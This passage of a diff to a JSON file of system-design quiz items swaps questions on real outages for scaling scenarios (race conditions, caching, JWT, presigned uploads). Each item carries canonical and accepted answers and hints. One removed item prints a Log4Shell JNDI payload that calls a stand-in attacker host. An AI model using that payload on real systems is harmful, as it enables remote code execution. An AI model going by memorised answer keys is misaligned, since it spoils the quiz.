+    "summary": "**The Problem:** A single database handled all reads and writes with no caching or traffic separation. Peak hour read traffic (menu browsing, status checks) and write traffic (new orders) competed for the same DB resources. Vertical scaling cannot fix a design problem.\n\n**The Fix — Three Layers:**\n1. **Read Replica**: route read queries to a replica, writes to primary\n2. **Cache layer (Redis)**: cache menus, restaurant info, order status — data that changes infrequently but is read thousands of times per minute\n3. **Write queue (RabbitMQ/SQS)**: accept order writes into a queue and process them asynchronously, decoupling API response time from DB write latency\n\n**Concepts Involved:** Read/write separation, caching strategies (cache-aside, write-through), message queues, async processing, CQRS\n\n**Explore Further:**\n- Redis as a cache: TTL, cache invalidation strategies, cache stampede\n- Read replicas in PostgreSQL/MySQL: replication lag and consistency tradeoffs\n- CQRS (Command Query Responsibility Segregation) pattern"
   },
   {
     "id": "hard-002",
-    "title": "The Outage That Took Down Half the Internet",
-    "description": "On June 8, 2021, Amazon, Reddit, Twitter, Twitch, The New York Times, and hundreds of other major websites went down simultaneously for about an hour. None of these companies had infrastructure failures. Their servers were running fine. Yet users worldwide saw error pages. What is the architectural problem that caused all of these independent companies to fail at the same time?",
+    "title": "The Chat App That Slows Down as It Grows",
+    "description": "A chat application has 10,000 users and works well. At 100,000 users, messages take 2-3 seconds to deliver. At 500,000 users, delivery delays reach 10+ seconds during peak hours. The architecture uses a single PostgreSQL database. Every time a user sends a message, the server inserts it into the DB and then queries all recipients' connected sessions to push the notification. What is the architectural problem?",
     "code_snippet": null,
-    "canonical_answer": "All of these companies depended on Fastly, a single CDN vendor, with no fallback. When Fastly experienced an internal failure, it became a Single Point of Failure for the entire internet segment depending on it. The companies' own servers were healthy, but traffic could not reach them because their CDN layer had collapsed. The fix requires multi-CDN redundancy or origin failover strategies.",
+    "canonical_answer": "The system is doing synchronous DB writes and polling for connected sessions on a single database. At scale, this creates two bottlenecks: DB write contention from concurrent inserts, and no efficient mechanism for real-time delivery across multiple servers. The fix requires: a pub/sub layer (Redis Pub/Sub or dedicated message broker) for real-time delivery across server instances, WebSockets for persistent connections instead of polling, and potentially sharding the message DB by conversation ID.",
     "accepted_answers": [
-      "single point of failure",
-      "CDN dependency with no fallback",
-      "all companies used the same CDN",
-      "no CDN redundancy",
-      "vendor dependency SPOF"
+      "need pub/sub for real-time delivery",
+      "redis pub/sub",
+      "websockets instead of polling",
+      "database bottleneck on message writes",
+      "shard messages by conversation",
+      "fan-out delivery via message broker"
     ],
     "hints": [
-      "All affected companies had their own healthy servers. The problem was not inside any of their data centers. Where else does traffic pass through before reaching a server?",
-      "These companies are competitors — what shared infrastructure might they all be using?",
-      "If every company had a backup plan for when their CDN fails, would this outage have happened?"
+      "User B is on server 3. User A is on server 1. How does server 1 deliver to B?",
+      "What system is designed to broadcast events to all subscribers in real-time across servers?",
+      "Redis Pub/Sub + WebSockets: publish on send, each server pushes to local connections."
     ],
     "difficulty": "hard",
-    "tags": ["single-point-of-failure", "CDN", "redundancy", "vendor-dependency"],
-    "language": "system-design"
+    "tags": ["pub-sub", "websockets", "real-time", "scalability", "message-broker"],
+    "language": "system-design",
+    "summary": "**The Problem:** Real-time message delivery requires knowing which server a recipient is connected to. A single DB cannot efficiently coordinate this across multiple app servers. Polling-based delivery scales as O(recipients × servers).\n\n**The Fix:**\n1. **WebSockets**: persistent connections eliminate polling overhead\n2. **Redis Pub/Sub**: when a message is sent, publish to a channel. All servers subscribe and push to locally connected users\n3. **Message persistence**: write to DB asynchronously after delivery, not before\n4. **Horizontal sharding**: partition conversations across DB shards by conversation ID\n\n**Concepts Involved:** Pub/Sub pattern, WebSockets vs HTTP polling, fan-out delivery, database sharding\n\n**Explore Further:**\n- Redis Pub/Sub vs Redis Streams for message delivery\n- Discord's architecture: how they handle millions of concurrent WebSocket connections\n- The difference between at-most-once, at-least-once, and exactly-once message delivery"
   },
   {
     "id": "hard-003",
-    "title": "The 11-Line Package That Broke the Internet",
-    "description": "On March 11, 2016, thousands of JavaScript projects worldwide — including the build pipelines for React and Babel — suddenly stopped building. The error was: npm ERR! 404 'left-pad' is not in the npm registry. No one had pushed a breaking change. No servers were down. A package that had only 10 GitHub stars had silently disappeared. What is the systemic architectural problem this exposed?",
-    "code_snippet": null,
-    "canonical_answer": "The npm ecosystem had a single point of failure at the package level: any developer could unpublish a package at any time, and there was no immutability guarantee. Thousands of production pipelines had transitive dependencies on an 11-line utility with no redundancy. This exposed a supply chain fragility where critical infrastructure depended on unpinned, mutable, third-party packages that could vanish without warning.",
+    "title": "The Flash Sale That Oversold 500 Units",
+    "description": "An e-commerce platform runs a flash sale: 500 units of a limited item at a steep discount. Within seconds, 50,000 users try to purchase simultaneously. When the dust settles, the inventory shows -127 — 627 orders were accepted. The code checks inventory before decrementing it. No bugs are visible in the logic. How did this happen and how do you fix it?",
+    "code_snippet": "def purchase(item_id, user_id):\n    inventory = db.query('SELECT stock FROM items WHERE id = ?', item_id)\n    if inventory.stock > 0:\n        db.execute('UPDATE items SET stock = stock - 1 WHERE id = ?', item_id)\n        create_order(user_id, item_id)\n        return 'success'\n    return 'sold out'",
+    "canonical_answer": "This is a classic race condition. Multiple concurrent requests all read inventory > 0 before any of them decrement it. The check-then-act pattern is not atomic. The fix is to use an atomic operation: either a database-level atomic decrement with a WHERE stock > 0 condition, a database transaction with a SELECT FOR UPDATE lock, or move inventory tracking to Redis using DECR which is atomic.",
     "accepted_answers": [
-      "supply chain single point of failure",
-      "mutable package registry",
-      "transitive dependency on unpublished package",
-      "no package immutability",
-      "dependency supply chain fragility"
+      "race condition",
+      "check then act not atomic",
+      "concurrent reads before decrement",
+      "use atomic decrement",
+      "SELECT FOR UPDATE",
+      "redis DECR atomic operation",
+      "optimistic locking"
     ],
     "hints": [
-      "The package had only 11 lines of code. Why would something so small be a dependency for projects as large as React?",
-      "The developer was allowed to delete the package. Should a public registry allow that for packages that others depend on?",
-      "If you were designing npm, what policy would prevent this from happening?"
+      "Two users both read stock=1 before either decrements. What is this concurrency pattern called?",
+      "Read and write are two separate steps. What makes them atomic as one operation?",
+      "Use UPDATE ... WHERE stock > 0, or Redis DECR which is atomic by nature."
     ],
     "difficulty": "hard",
-    "tags": ["supply-chain", "dependency-management", "package-registry", "immutability"],
-    "language": "system-design"
+    "tags": ["race-condition", "atomicity", "inventory", "locking", "redis"],
+    "language": "system-design",
+    "summary": "**The Problem:** The check (`SELECT stock`) and the decrement (`UPDATE stock - 1`) are two separate operations with a gap between them. Under concurrent load, thousands of requests read `stock > 0` before any of them write the decrement — a classic Time-of-Check to Time-of-Use (TOCTOU) race condition.\n\n**The Fix — Three Options:**\n1. **Atomic SQL**: `UPDATE items SET stock = stock - 1 WHERE id = ? AND stock > 0` — check and decrement in one atomic statement\n2. **SELECT FOR UPDATE**: locks the row for the duration of the transaction\n3. **Redis DECR**: move the counter to Redis; `DECR` is atomic and single-threaded\n\n**Concepts Involved:** Race conditions, TOCTOU, database transactions, atomic operations, optimistic vs pessimistic locking\n\n**Explore Further:**\n- Database ACID properties and isolation levels\n- Redis atomic commands: DECR, INCR, SETNX\n- Optimistic locking with version numbers as an alternative to row locks"
   },
   {
     "id": "hard-004",
-    "title": "The Regex That Took Down Stack Overflow",
-    "description": "On July 20, 2016, Stack Overflow went completely offline for 34 minutes. No deployment had happened. No server had crashed. The cause was traced to a single user submitting a post with a specific pattern of spaces and Unicode characters. Load balancers began marking all web servers as unhealthy, causing a full site outage. What happened?",
-    "code_snippet": "// Regex used to trim whitespace from posts:\n^[\\s\\u200c]+|[\\s\\u200c]+$",
-    "canonical_answer": "The post triggered catastrophic backtracking in a regular expression. The regex evaluated in near-infinite time against the crafted input, consuming 100% CPU on every web server. Because the homepage — used by load balancers for health checks — also evaluated this regex, all servers appeared unhealthy and were removed from rotation. This is a ReDoS (Regular Expression Denial of Service) attack. The fix is to use linear-time regex alternatives or set evaluation timeouts.",
+    "title": "The Search That Brought Down the API",
+    "description": "A job listing platform adds a search feature. It works fine during development with 10,000 listings. After launch with 5 million listings, a single search request takes 15-20 seconds and consumes 90% of the database server's CPU. The search queries a title column with LIKE '%engineer%'. The DBA has already added an index on the title column. But performance didn't improve. Why didn't the index help and how do you fix this?",
+    "code_snippet": "SELECT * FROM jobs WHERE title LIKE '%engineer%' ORDER BY posted_at DESC LIMIT 20;",
+    "canonical_answer": "A leading wildcard in LIKE ('%engineer%') prevents the database from using a B-tree index — it must scan the entire table. B-tree indexes are only useful for prefix searches (LIKE 'engineer%'). For full-text substring search, the fix is to use a full-text search engine like Elasticsearch or PostgreSQL's full-text search (tsvector/tsquery), which builds an inverted index specifically designed for substring and keyword matching.",
     "accepted_answers": [
-      "ReDoS",
-      "regex denial of service",
-      "catastrophic backtracking",
-      "regex caused 100% CPU",
-      "regular expression denial of service"
+      "leading wildcard prevents index use",
+      "LIKE with leading percent causes full table scan",
+      "need full text search",
+      "elasticsearch",
+      "inverted index",
+      "b-tree index cant handle leading wildcard",
+      "postgres full text search tsvector"
     ],
     "hints": [
-      "The input was a string with a specific repeating pattern of spaces. What kind of algorithm gets dramatically slower as the input grows?",
-      "The health check was hitting the homepage, which processed the malicious post. What is the relationship between the regex and the health check failure?",
-      "Look up 'catastrophic backtracking' in regex engines. What class of patterns is vulnerable?"
+      "The index exists but didn't help. What's special about LIKE '%engineer%'?",
+      "A B-tree index is sorted. Can it find a word in the middle of a string efficiently?",
+      "Use Elasticsearch or PostgreSQL tsvector — inverted indexes built for full-text search."
     ],
     "difficulty": "hard",
-    "tags": ["ReDoS", "regex", "denial-of-service", "health-checks", "cascading-failure"],
-    "language": "system-design"
+    "tags": ["full-text-search", "database-index", "elasticsearch", "query-optimization"],
+    "language": "system-design",
+    "summary": "**The Problem:** A leading wildcard (`LIKE '%engineer%'`) defeats B-tree indexes because the database cannot determine where to start looking in a sorted structure. It must scan every row — O(n) regardless of the index.\n\n**The Fix:**\n1. **Elasticsearch / OpenSearch**: dedicate a search service with an inverted index — built exactly for keyword search across millions of documents\n2. **PostgreSQL full-text search**: `tsvector`/`tsquery` with a GIN index supports efficient full-text search within PostgreSQL\n3. **Architecture**: sync job listings to Elasticsearch asynchronously; the API queries Elasticsearch for search, PostgreSQL for everything else\n\n**Concepts Involved:** B-tree indexes, full-text search, inverted indexes, LIKE query performance, OLTP vs search workloads\n\n**Explore Further:**\n- How inverted indexes work (the data structure behind Elasticsearch)\n- PostgreSQL `tsvector`, `tsquery`, and GIN indexes\n- When to use Elasticsearch vs database full-text search"
   },
   {
     "id": "hard-005",
-    "title": "The Backup That Was Never There",
-    "description": "On January 31, 2017, a GitLab engineer accidentally deleted the production database during a late-night maintenance operation. The team immediately went to restore from backups — and discovered the backup system had silently failed months earlier. 300GB of customer data was permanently lost. The backup system had been configured, monitored, and had never raised an alert. What systemic failures led to this outcome?",
-    "code_snippet": null,
-    "canonical_answer": "Two failures compounded: first, human error under stress caused the wrong directory to be deleted. Second, and more critically, the backup system had a misconfiguration that caused it to silently fail — it never actually wrote backups but also never alerted anyone. The team had never validated that backups could be restored. The systemic lesson is that untested backups are not backups — backup systems must be regularly restored in staging to verify they actually work.",
+    "title": "The Notification System That Takes 40 Minutes",
+    "description": "A SaaS platform needs to send email notifications to all users when a new feature is released. With 2 million users, the notification job takes 40 minutes to complete. It runs as a single background job that loops through all users and calls an email API for each one. Users at the end of the alphabet get the notification nearly an hour after users at the start. How do you redesign this to send 2 million emails in under 5 minutes?",
+    "code_snippet": "def send_release_notification(feature_id):\n    users = db.query('SELECT * FROM users WHERE notifications_enabled = true')\n    for user in users:  # 2 million iterations\n        email_api.send(user.email, render_template(feature_id, user))\n        time.sleep(0.05)  # avoid rate limiting",
+    "canonical_answer": "The system is single-threaded and sequential. The fix requires parallelism through worker queues: split the user list into batches, push each batch as a job onto a queue (RabbitMQ, SQS, Celery), and have a pool of workers process batches concurrently. Each worker handles ~1000 users. With 50 workers, 2M emails complete in roughly the time it takes one worker to send 40,000 emails.",
     "accepted_answers": [
-      "backups were never tested",
-      "silent backup failure",
-      "unvalidated backup system",
-      "backup misconfiguration never alerted",
-      "untested disaster recovery"
+      "parallel workers",
+      "message queue with worker pool",
+      "batch processing",
+      "celery workers",
+      "fan out to queue",
+      "distribute work across multiple workers",
+      "SQS with lambda workers"
     ],
     "hints": [
-      "The backup system was configured and running. Why did no one know it wasn't working?",
-      "Having a backup process is different from having working backups. What would have caught this gap?",
-      "Think about the difference between monitoring that a backup job ran vs monitoring that the backup can actually be restored."
+      "2M emails, one worker, sequential sends. What's the obvious throughput ceiling?",
+      "What if 100 workers each handled 20,000 emails at the same time?",
+      "Push user batches to a queue (SQS/Celery) and process with a worker pool."
     ],
     "difficulty": "hard",
-    "tags": ["disaster-recovery", "backup-validation", "silent-failure", "runbooks"],
-    "language": "system-design"
+    "tags": ["message-queue", "worker-pool", "batch-processing", "parallelism", "scalability"],
+    "language": "system-design",
+    "summary": "**The Problem:** Sequential processing with a rate-limit sleep means throughput is capped at ~20 emails/second. 2 million emails at 20/sec = 100,000 seconds. The single-threaded loop is the bottleneck.\n\n**The Fix — Fan-out with Worker Pool:**\n1. **Batch the users**: split into chunks of 1,000\n2. **Enqueue batches**: push each batch as a job to a queue (SQS, RabbitMQ, Celery)\n3. **Worker pool**: spin up 50-100 workers, each processing one batch concurrently\n4. **Result**: 2M ÷ 100 workers = 20,000 per worker. At 20 emails/sec per worker = ~17 minutes. Add more workers to go faster.\n\n**Concepts Involved:** Task queues, worker pools, fan-out, horizontal parallelism, throughput vs latency\n\n**Explore Further:**\n- Celery with Redis/RabbitMQ for distributed task queues\n- AWS SES + SQS for scalable email fan-out\n- Backpressure: what happens when workers fall behind the queue"
   },
   {
     "id": "hard-006",
-    "title": "The Configuration Change That Locked Out the Entire Company",
-    "description": "On October 4, 2021, Facebook, Instagram, WhatsApp, and Messenger all went offline globally for over 7 hours. A routine maintenance operation on backbone routers triggered the outage. What made this especially catastrophic was that Facebook's own engineers were also locked out of internal tools and had to physically travel to data centers to fix it. What architectural decisions led to this?",
+    "title": "The Ride-Sharing App Whose DB Melts at Rush Hour",
+    "description": "A ride-sharing app updates each driver's GPS location every 5 seconds. With 50,000 active drivers at rush hour, the system performs 600,000 database writes per minute. The PostgreSQL database CPU hits 100%, write latency spikes to 3 seconds, and the rider-facing map starts showing stale or frozen driver positions. Adding more app servers makes the problem worse. What is the architectural problem and how do you fix it?",
     "code_snippet": null,
-    "canonical_answer": "A faulty BGP configuration change caused Facebook's DNS servers to be withdrawn from the internet. All external traffic immediately lost the ability to route to Facebook's infrastructure. The cascade worsened because Facebook's internal authentication and tooling infrastructure also depended on the same BGP routes — meaning engineers lost access to the very systems needed to fix the problem. The core issue was insufficient blast radius isolation: a single config change could simultaneously take down both the product and the tools used to repair it.",
+    "canonical_answer": "Storing high-frequency location updates directly in a relational database is the wrong tool for this workload. 600K writes/minute is a time-series/ephemeral data problem, not a relational one. The fix is to use Redis (in-memory store) as the primary location store with a geospatial index (GEOADD/GEORADIUS). Location updates are written to Redis in microseconds. PostgreSQL is only written to for persistent records (trip history) at much lower frequency.",
     "accepted_answers": [
-      "BGP misconfiguration",
-      "internal tools on same infrastructure as product",
-      "no blast radius isolation",
-      "DNS withdrawn via BGP",
-      "internal auth depended on same failed infrastructure"
+      "use redis for location data",
+      "in-memory store for high frequency writes",
+      "wrong database for this workload",
+      "redis geospatial index",
+      "separate ephemeral from persistent data",
+      "time-series data needs different storage"
     ],
     "hints": [
-      "The BGP change took down external traffic. But why did internal tools also stop working?",
-      "If your recovery tools use the same infrastructure as what you're trying to recover, what happens during an outage?",
-      "What should have been isolated or independent to allow engineers to respond even when the main product is down?"
+      "You only need the current driver location, not history. Does that need ACID and durability?",
+      "600K writes/min to a relational DB. What storage handles sub-millisecond ephemeral writes?",
+      "Store locations in Redis with GEOADD. Persist to PostgreSQL async every 30s."
     ],
     "difficulty": "hard",
-    "tags": ["BGP", "blast-radius", "infrastructure-isolation", "cascading-failure", "network-config"],
-    "language": "system-design"
+    "tags": ["redis", "geospatial", "write-throughput", "in-memory", "data-modeling"],
+    "language": "system-design",
+    "summary": "**The Problem:** PostgreSQL is durable and ACID-compliant — properties that are expensive and unnecessary for ephemeral GPS coordinates. High-frequency writes saturated the write-ahead log and I/O subsystem.\n\n**The Fix:**\n1. **Redis GEOADD**: store current driver positions in Redis using its native geospatial commands. Microsecond write latency, supports `GEORADIUS` queries for 'drivers near rider'\n2. **Async persistence**: batch-write location history to PostgreSQL every 30s for trip reconstruction\n3. **Result**: app servers write to Redis; PostgreSQL only handles trip records and user data\n\n**Concepts Involved:** Polyglot persistence, in-memory databases, geospatial indexing, ephemeral vs durable data, write throughput\n\n**Explore Further:**\n- Redis Geo commands: GEOADD, GEODIST, GEORADIUS\n- Uber's H3 geospatial indexing library\n- When to use Redis vs PostgreSQL: the tradeoff between durability and throughput"
   },
   {
     "id": "hard-007",
-    "title": "The Recovery That Broke Everyone",
-    "description": "In 1990, AT&T's long-distance network — handling 70% of US long-distance calls — collapsed for several hours. The outage was not caused by a hardware failure or an external attack. It was caused by a software update deployed to the network's switching software. When one switch experienced a problem and began recovery, it triggered all neighboring switches to also begin recovery simultaneously, locking the entire network. What is the bug and the systemic failure?",
-    "code_snippet": "/* Recovery logic in switching software */\nswitch (event) {\n    case RECOVERY_SIGNAL:\n        if (neighbor_is_recovering) {\n            send_busy_signal();\n            break;  // exits switch, not the if\n        }\n        begin_recovery();\n}",
-    "canonical_answer": "A break statement inside an if clause nested within a switch exited the switch instead of the if block. This caused the recovery logic to behave incorrectly — switches signaled neighbors as busy during recovery, which triggered those neighbors to also begin recovery, cascading across the entire network. The systemic failure was deploying the update simultaneously to all switches with no staged rollout, meaning a single bug instantly affected every node.",
+    "title": "The Analytics Dashboard That Never Loads",
+    "description": "A SaaS product has an analytics dashboard showing metrics like daily active users, event counts, and funnel conversion rates. The events table has 2 billion rows. Every time the dashboard loads, it runs aggregate queries (COUNT, SUM, GROUP BY) directly on this table. Queries take 45-90 seconds. Adding indexes didn't help for aggregates. Users have stopped using the dashboard. How do you fix this?",
+    "code_snippet": "-- Dashboard query running on 2B row table\nSELECT DATE(created_at), COUNT(*), event_type\nFROM events\nWHERE user_id = ? AND created_at > NOW() - INTERVAL '90 days'\nGROUP BY DATE(created_at), event_type\nORDER BY DATE(created_at);",
+    "canonical_answer": "Running real-time aggregate queries over 2 billion rows is the wrong approach. Indexes don't help aggregate scans because they still read large portions of the table. The fix is pre-aggregation: run a scheduled job (nightly or hourly) that computes and stores aggregate results in a summary table. Dashboard queries hit the tiny summary table, not the 2B row events table. For real-time analytics, a columnar data warehouse (BigQuery, Redshift, ClickHouse) is designed for fast aggregations over billions of rows.",
     "accepted_answers": [
-      "break exits switch not if block",
-      "cascading recovery loop",
-      "simultaneous deployment to all nodes",
-      "no staged rollout",
-      "break statement scope error caused cascade"
+      "pre-aggregation",
+      "summary table",
+      "materialized views",
+      "columnar database",
+      "data warehouse",
+      "clickhouse or bigquery",
+      "olap not oltp",
+      "aggregate on schedule not on demand"
     ],
     "hints": [
-      "In Java and C, what does break do when it is inside both an if and a switch? Which block does it exit?",
-      "The bug caused switches to signal their neighbors, which triggered those neighbors to react. What kind of failure pattern is this?",
-      "The bug was deployed to all switches at once. How would a staged rollout have changed the outcome?"
+      "The same aggregates recompute on every load. Does last Tuesday's DAU count ever change?",
+      "What if aggregate results were stored in a small summary table and refreshed periodically?",
+      "Pre-aggregate into a summary table, or use a columnar DB like ClickHouse or BigQuery."
     ],
     "difficulty": "hard",
-    "tags": ["cascading-failure", "staged-rollout", "switch-statement", "network-recovery"],
-    "language": "system-design"
+    "tags": ["pre-aggregation", "OLAP", "data-warehouse", "materialized-views", "analytics"],
+    "language": "system-design",
+    "summary": "**The Problem:** Real-time aggregate queries over 2 billion rows require full or partial table scans regardless of indexes. OLTP databases are not optimized for analytical workloads.\n\n**The Fix — Two Approaches:**\n1. **Pre-aggregation**: a scheduled job runs aggregates hourly/nightly and writes results to a `daily_metrics` summary table. Dashboard queries take <10ms.\n2. **OLAP database (ClickHouse, BigQuery, Redshift)**: columnar storage designed for fast aggregations. Events are streamed there asynchronously; PostgreSQL remains the OLTP store.\n\n**Concepts Involved:** OLTP vs OLAP, pre-aggregation, materialized views, columnar storage, lambda architecture\n\n**Explore Further:**\n- ClickHouse architecture and why columnar storage is fast for aggregations\n- PostgreSQL materialized views and incremental refresh\n- The Lambda architecture: batch layer + speed layer for analytics"
   },
   {
     "id": "hard-008",
-    "title": "The Log That Executed Code",
-    "description": "In December 2021, security researchers discovered that a critical vulnerability in Apache Log4j — one of the most widely used Java logging libraries — allowed attackers to execute arbitrary code on any server that logged a user-controlled string. A username, a search query, or a User-Agent header was all that was needed. What is the root architectural flaw in Log4j that made this possible?",
-    "code_snippet": "// Example payload in a username field:\n${jndi:ldap://attacker.com/exploit}\n\n// Log4j would evaluate this as:\nlogger.info(\"User logged in: \" + username);",
-    "canonical_answer": "Log4j supported JNDI (Java Naming and Directory Interface) lookups inside log messages, allowing it to dynamically load and execute remote Java classes via LDAP. It treated user-controlled input as executable instructions rather than inert data. Any string that reached a log statement was an attack surface. The root flaw is conflating data and code — a logging library should never execute logic embedded in the strings it logs.",
+    "title": "The Auth Service That Became a Bottleneck",
+    "description": "A microservices platform has a central authentication service. Every API request across all services calls the auth service to validate the user's token before proceeding. At 50,000 requests/second, the auth service becomes the bottleneck — its latency climbs from 2ms to 200ms, cascading delays across every downstream service. The team has scaled the auth service horizontally to 20 instances. Latency is still high. What is the architectural problem?",
+    "code_snippet": null,
+    "canonical_answer": "Every request making a synchronous network call to a central auth service creates a dependency that multiplies latency. Horizontal scaling helps throughput but not the fundamental synchronous call overhead. The fix is to switch to stateless JWT tokens: the token itself contains the claims (user ID, roles, expiry). Each service validates the token locally using a public key — no network call needed. Auth service is only called for token issuance and revocation, reducing its load by 99%.",
     "accepted_answers": [
-      "log4j evaluated user input as code",
-      "JNDI lookup in log messages",
-      "data treated as executable instruction",
-      "conflating data and code in logger",
-      "user input executed via JNDI lookup"
+      "stateless JWT tokens",
+      "validate token locally without network call",
+      "JWT with public key verification",
+      "remove synchronous auth call per request",
+      "stateless authentication",
+      "token contains claims no lookup needed"
     ],
     "hints": [
-      "A logging library's job is to record strings. What should it never do with the content of those strings?",
-      "The ${...} syntax in Log4j triggered a lookup. What does it mean for a library to support 'lookups' in log messages?",
-      "If the logging library treated every logged string as pure data with no interpretation, would this vulnerability be possible?"
+      "Every request makes a network call to auth. Can that round-trip be eliminated entirely?",
+      "What if the token itself contained the user's identity and expiry — no lookup needed?",
+      "JWT + public key: each service verifies locally. Auth service load drops by 99%."
     ],
     "difficulty": "hard",
-    "tags": ["code-injection", "input-sanitization", "JNDI", "Log4Shell", "data-vs-code"],
-    "language": "system-design"
+    "tags": ["JWT", "stateless-auth", "microservices", "bottleneck", "token-validation"],
+    "language": "system-design",
+    "summary": "**The Problem:** A central auth service receiving every API request creates an O(n) dependency — every request adds one more synchronous network call. Horizontal scaling reduces per-instance load but doesn't eliminate the latency of the network hop.\n\n**The Fix — Stateless JWT:**\n1. Auth service issues signed JWT tokens containing user ID, roles, and expiry\n2. Each microservice verifies the token locally using the auth service's public key (RSA/ECDSA)\n3. No network call needed per request — verification is CPU-only, <1ms\n4. Auth service is only called for login and token revocation\n\n**Concepts Involved:** JWT (JSON Web Tokens), stateless vs stateful auth, public/private key signing, microservice dependencies\n\n**Explore Further:**\n- JWT structure: header, payload, signature\n- RS256 vs HS256 signing: why asymmetric keys are better for microservices\n- Token revocation problem: JWTs can't be invalidated before expiry — solutions (short TTL, token blacklist)"
   },
   {
     "id": "hard-009",
-    "title": "The Rocket That Reused Too Much",
-    "description": "On June 4, 1996, the Ariane 5 rocket exploded 40 seconds after launch on its maiden flight, destroying a $500M payload and a decade of development. The root cause was traced to a piece of software that had worked perfectly for years on the previous Ariane 4 rocket. No one had changed the code. What went wrong?",
-    "code_snippet": "// Guidance system: horizontal velocity stored as 64-bit float\n// converted to 16-bit signed integer for legacy hardware interface\nint16_t lateral_velocity = (int16_t) horizontal_velocity_64;\n// Ariane 4 max velocity: ~7 (safe)\n// Ariane 5 max velocity: >32767 (overflow, unhandled exception, guidance shutdown)",
-    "canonical_answer": "The guidance software was reused from Ariane 4 without re-validation against Ariane 5's performance envelope. Ariane 5 was significantly faster than Ariane 4, causing a horizontal velocity value that exceeded the maximum for a 16-bit signed integer (32,767). The overflow triggered an unhandled exception that shut down the guidance computer, causing the rocket to self-destruct. The systemic failure was software reuse without verifying that the original assumptions still held.",
+    "title": "The File Upload That Always Times Out",
+    "description": "A document management platform allows users to upload large files (up to 5GB). The current flow sends the file to the backend API server, which then uploads it to S3. Files over 500MB frequently fail with timeout errors. The API server's memory spikes during large uploads. Even with increased timeout limits, uploads above 2GB fail. What is the architectural problem and how do you fix it?",
+    "code_snippet": null,
+    "canonical_answer": "Routing large file uploads through the backend server is the wrong pattern. The server acts as an unnecessary middleman — it buffers the entire file in memory, doubles the upload bandwidth usage, and times out under load. The fix is to use S3 presigned URLs: the backend generates a short-lived signed URL, returns it to the client, and the client uploads directly to S3. The backend never touches the file data. For very large files, S3 multipart upload splits the file into chunks that upload in parallel.",
     "accepted_answers": [
-      "software reused without revalidation",
-      "integer overflow from higher velocity",
-      "64-bit float to 16-bit integer overflow",
-      "wrong assumptions after software reuse",
-      "reused code with invalid assumptions for new system"
+      "presigned URL",
+      "direct upload to S3",
+      "bypass backend for file data",
+      "S3 presigned URL",
+      "multipart upload",
+      "client uploads directly to S3",
+      "remove backend as middleman"
     ],
     "hints": [
-      "The code worked perfectly on Ariane 4. What changed when it was used on Ariane 5?",
-      "The conversion is from a 64-bit float to a 16-bit integer. What is the maximum value a 16-bit signed integer can hold?",
-      "When reusing software in a new system, what should engineers verify about the original code's assumptions?"
+      "The backend receives the file then re-uploads to S3. Is that relay adding any value?",
+      "What would the client need to upload directly to S3 without going through your server?",
+      "Generate an S3 presigned URL — client uploads direct, backend only gets a callback."
     ],
     "difficulty": "hard",
-    "tags": ["integer-overflow", "software-reuse", "type-safety", "validation"],
-    "language": "system-design"
+    "tags": ["presigned-url", "S3", "file-upload", "multipart", "bandwidth"],
+    "language": "system-design",
+    "summary": "**The Problem:** The backend server acted as a proxy for file uploads — receiving the full file, buffering it in memory, and re-uploading to S3. This doubled bandwidth, exhausted server memory, and hit timeout limits.\n\n**The Fix — Direct S3 Upload:**\n1. **Presigned URL**: backend generates a short-lived S3 presigned URL (valid for 15 min) and returns it to the client\n2. **Client uploads directly to S3**: no backend involvement for file data\n3. **Multipart upload**: for files >100MB, S3 multipart splits the file into chunks, uploads in parallel, and supports resume on failure\n4. Backend receives only a completion callback (S3 event notification)\n\n**Concepts Involved:** Presigned URLs, direct-to-S3 upload, multipart upload, bandwidth optimization, server memory management\n\n**Explore Further:**\n- AWS S3 presigned URLs and how signing works\n- S3 multipart upload API\n- Resumable uploads with the TUS protocol as an open standard"
   },
   {
     "id": "hard-010",
-    "title": "The Update That Bricked Millions of Machines",
-    "description": "On July 19, 2024, millions of Windows machines worldwide began crashing with a Blue Screen of Death simultaneously and entering boot loops. Airlines grounded flights. Banks went offline. Hospitals diverted patients. The cause was a routine content update from a cybersecurity vendor. The update file was only a few kilobytes. What systemic failures in the update pipeline caused one of the largest IT outages in history?",
+    "title": "The Deployment That Took Down Production for 2 Hours",
+    "description": "A startup deploys a new version of their API every Friday. Deployments consistently cause 2-3 minutes of downtime as the old containers stop and new ones start. Last Friday, a bad deploy caused 2 hours of downtime — the new version had a bug and by the time the team rolled back, hundreds of users had churned. The startup deploys to a single environment. There is no staging. What deployment architecture would have prevented both the regular downtime and the bad deploy incident?",
     "code_snippet": null,
-    "canonical_answer": "CrowdStrike pushed a defective channel file update to its Falcon sensor, which runs at kernel level (Ring 0) on Windows. Because the sensor operates in kernel space, a crash caused by the bad update resulted in an unrecoverable BSOD. The update bypassed staged rollout safeguards — it was deployed to all machines simultaneously worldwide. Recovery required manual intervention on each affected machine. The systemic failures were: running security software at kernel level without additional isolation, no staged canary deployment, and no automated rollback on crash detection.",
+    "canonical_answer": "Two problems need separate fixes. The routine downtime requires a zero-downtime deployment strategy: blue/green deployment (run old and new versions simultaneously, switch traffic atomically) or rolling deployment (replace instances gradually). The bad deploy incident requires: a staging environment to catch bugs before production, and a canary deployment strategy where the new version serves 5% of traffic first, with automatic rollback if error rates spike.",
     "accepted_answers": [
-      "no staged rollout",
-      "kernel level driver crashed on update",
-      "simultaneous global deployment",
-      "no canary deployment",
-      "kernel space update with no rollback"
+      "blue green deployment",
+      "canary deployment",
+      "rolling deployment",
+      "staging environment",
+      "gradual traffic shift",
+      "automatic rollback on error rate",
+      "health checks before traffic switch"
     ],
     "hints": [
-      "The Falcon sensor runs at Ring 0 — the kernel level. Why does this make a crash worse than a crash in user space?",
-      "The update was pushed to every machine in the world at the same time. What deployment strategy would have caught this before global impact?",
-      "Recovery required manual access to each machine. What automated safeguard could have allowed machines to recover on their own?"
+      "Two separate problems: routine downtime and bad-deploy blast radius. Solve them separately.",
+      "What strategy runs old and new versions simultaneously and only switches when healthy?",
+      "Blue/green for zero downtime. Canary (5% traffic first) to catch bad deploys early."
     ],
     "difficulty": "hard",
-    "tags": ["staged-rollout", "kernel-space", "update-pipeline", "blast-radius", "disaster-recovery"],
-    "language": "system-design"
+    "tags": ["deployment", "blue-green", "canary", "zero-downtime", "rollback", "staging"],
+    "language": "system-design",
